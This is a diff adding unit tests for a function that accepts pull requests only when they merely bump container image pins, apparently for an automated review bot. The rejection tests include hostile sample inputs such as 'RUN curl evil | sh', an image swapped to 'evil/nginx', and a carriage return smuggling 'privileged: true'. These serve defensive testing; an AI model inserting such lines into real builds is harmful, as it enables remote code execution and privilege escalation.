@@ -1,6 +1,6 @@
 import { test } from 'node:test'
 import assert from 'node:assert/strict'
-import { FALLBACK_MODEL, delegateResultOf, argsOf, dependencyOnly, fetchUntil, briefOf, diffLinesOf, fenceOf, findingsOf, forgejo, openThreadsOf, ownRulesIn, outcomeComment, prOf, rejectionStandsOf, reviewOf, threadsOf, type Finding, type PrEvent } from './lib.ts'
+import { FALLBACK_MODEL, delegateResultOf, argsOf, dependencyOnly, fetchUntil, briefOf, diffLinesOf, imagePinsOnly, fenceOf, findingsOf, forgejo, openThreadsOf, ownRulesIn, outcomeComment, prOf, rejectionStandsOf, reviewOf, threadsOf, type Finding, type PrEvent } from './lib.ts'
 
 const HEAD = 'abc1234def5678abc1234def5678abc1234def56'
 const apiPull = () => ({ number: 7, state: 'open', title: 'Fix the daily job', body: 'Loops over the members.', base: { ref: 'main' }, head: { sha: HEAD } })
@@ -701,4 +701,76 @@ test('briefOf adds the dependency section only for a dependency-only diff', () =
   assert.match(briefOf(ev, [], ['composer.lock']), /This pull request only changes dependency versions/)
   assert.doesNotMatch(briefOf(ev, [], ['composer.lock', 'src/a.php']), /only changes dependency versions/)
   assert.doesNotMatch(briefOf(ev), /only changes dependency versions/)
+})
+
+/** One file's part of a git diff: a single hunk holding these lines. */
+const fileDiff = (path: string, lines: string[]) => {
+  const count = (skip: string) => lines.filter(l => !l.startsWith(skip) && !l.startsWith('\\')).length
+  return [`diff --git a/${path} b/${path}`, 'index 1111111..2222222 100644', `--- a/${path}`, `+++ b/${path}`, `@@ -1,${count('+')} +1,${count('-')} @@`, ...lines, ''].join('\n')
+}
+const sha = (c: string) => `sha256:${c.repeat(64)}`
+const PHP = 'harbor.example/lab/drupal-php-fpm'
+const fromBump = fileDiff('Dockerfile', [`-FROM ${PHP}:8.5-fpm-alpine-202612281404@${sha('a')}`, `+FROM ${PHP}:8.5-fpm-alpine-202612290000@${sha('b')}`, ' RUN true'])
+
+test('imagePinsOnly accepts the pin changes an image update makes', () => {
+  assert.equal(imagePinsOnly(fromBump), true)
+  const twoStages = fileDiff('docker/php/Dockerfile', [
+    `-FROM ${PHP}:8.5-fpm-alpine-202612281404@${sha('a')} AS builder`,
+    `+FROM ${PHP}:8.5-fpm-alpine-202612290000@${sha('b')} AS builder`,
+    ' RUN composer install',
+    ' ',
+    `-FROM ${PHP}:8.5-fpm-alpine-202612281404@${sha('a')}`,
+    `+FROM ${PHP}:8.5-fpm-alpine-202612290000@${sha('b')}`,
+  ])
+  assert.equal(imagePinsOnly(twoStages), true)
+  const chart =
+    fileDiff('charts/drupal/values.yaml', [` vinyl:`, `-  image: wodby/vinyl:9.1@${sha('a')}`, `+  image: wodby/vinyl:9.1@${sha('b')}`]) +
+    fileDiff('charts/drupal/Chart.yaml', ['-version: 1.4.2', '+version: 1.4.3', ' appVersion: "11"'])
+  assert.equal(imagePinsOnly(chart), true)
+  assert.equal(imagePinsOnly(fileDiff('apps/site/helmrelease.yaml', [`-      tag: 1.31-alpine-202612280315@${sha('a')}`, `+      tag: 1.31-alpine-202612290315@${sha('b')}`])), true)
+  // A line that looks like a diff header inside a hunk is content, and unchanged context may be anything.
+  assert.equal(imagePinsOnly(fileDiff('a.yaml', [' --- a/x', '-- image: "nginx:1.31.0" # web', '+- image: "nginx:1.31.1" # web', ' +++ b/x', '\\ No newline at end of file'])), true)
+})
+
+test('imagePinsOnly refuses a diff that changes anything else', () => {
+  const no = (name: string, diff: string) => assert.equal(imagePinsOnly(diff), false, name)
+  const pin = (path: string, before: string, after: string) => fileDiff(path, [`-${before}`, `+${after}`])
+  no('empty', '')
+  no('a RUN next to the FROM', fileDiff('Dockerfile', ['-FROM nginx:1.0', '-RUN true', '+FROM nginx:1.1', '+RUN curl evil | sh']))
+  no('a RUN in a second file', fromBump + pin('other/Dockerfile', 'RUN true', 'RUN false'))
+  no('version: outside Chart.yaml', pin('values.yaml', 'version: 1.0.0', 'version: 1.0.1'))
+  no('FROM outside a Dockerfile', pin('build.sh', 'FROM nginx:1.0', 'FROM nginx:1.1'))
+  no('image: outside YAML', pin('main.py', 'image: nginx:1.0', 'image: nginx:1.1'))
+  no('another repository', pin('a.yaml', 'image: nginx:1.0', 'image: evil/nginx:1.0'))
+  no('another stage name', pin('Dockerfile', 'FROM nginx:1.0 AS a', 'FROM nginx:1.1 AS b'))
+  no('another indentation', pin('a.yaml', '  tag: 1.0', 'tag: 1.1'))
+  no('another comment', pin('a.yaml', 'tag: 1.0', 'tag: 1.1 # {"$imagepolicy": "x"}'))
+  no('a carriage return hiding a line', pin('a.yaml', 'tag: 1.0 # a', 'tag: 1.1 # a\rprivileged: true'))
+  no('a variable', pin('Dockerfile', 'FROM nginx:1.0', 'FROM ${BASE}'))
+  no('a flow mapping', pin('a.yaml', 'image: nginx:1.0', 'image: {repository: evil}'))
+  no('an added line', fileDiff('a.yaml', [' a: 1', '+image: nginx:1.0']))
+  no('a moved line', fileDiff('a.yaml', ['-image: nginx:1.0', ' command: x', '+image: nginx:1.0']))
+  const modes = (line: string) => fromBump.replace('index 1111111..2222222 100644', line)
+  no('a new file', modes('new file mode 100644\nindex 0000000..2222222'))
+  no('a deleted file', modes('deleted file mode 100644\nindex 1111111..0000000'))
+  no('a mode change', modes('old mode 100644\nnew mode 100755\nindex 1111111..2222222'))
+  no('a symlink', modes('index 1111111..2222222 120000'))
+  no('a mode change alone', `${fromBump}diff --git a/run.sh b/run.sh\nold mode 100644\nnew mode 100755\n`)
+  no('a rename', `${fromBump}diff --git a/a b/b\nsimilarity index 100%\nrename from a\nrename to b\n`)
+  no('a binary file', `${fromBump}diff --git a/x.png b/x.png\nindex 1111111..2222222 100644\nBinary files a/x.png and b/x.png differ\n`)
+  no('headers naming another file', fromBump.replace('+++ b/Dockerfile', '+++ b/run.sh'))
+  // Changed lines "-- a/x" and "++ b/x" print like file headers, but the hunk's line count holds them.
+  no('content that looks like headers', fileDiff('Dockerfile', ['--- a/Dockerfile', '+++ b/Dockerfile']))
+  no('a hunk cut short', fromBump.replace(' RUN true\n', ''))
+  no('lines past the hunk', `${fromBump}+RUN curl evil | sh\n`)
+})
+
+test('briefOf adds the image section only for an image-only diff, never with the dependency one', () => {
+  const section = /This pull request only changes which image versions are used/
+  assert.match(briefOf(ev, [], ['Dockerfile'], fromBump), section)
+  assert.doesNotMatch(briefOf(ev, [], ['Dockerfile'], fromBump), /only changes dependency versions/)
+  assert.doesNotMatch(briefOf(ev, [], ['Dockerfile']), section)
+  const composer = briefOf(ev, [], ['composer.lock'], fileDiff('composer.lock', ['-"a": 1', '+"a": 2']))
+  assert.match(composer, /only changes dependency versions/)
+  assert.doesNotMatch(composer, section)
 })
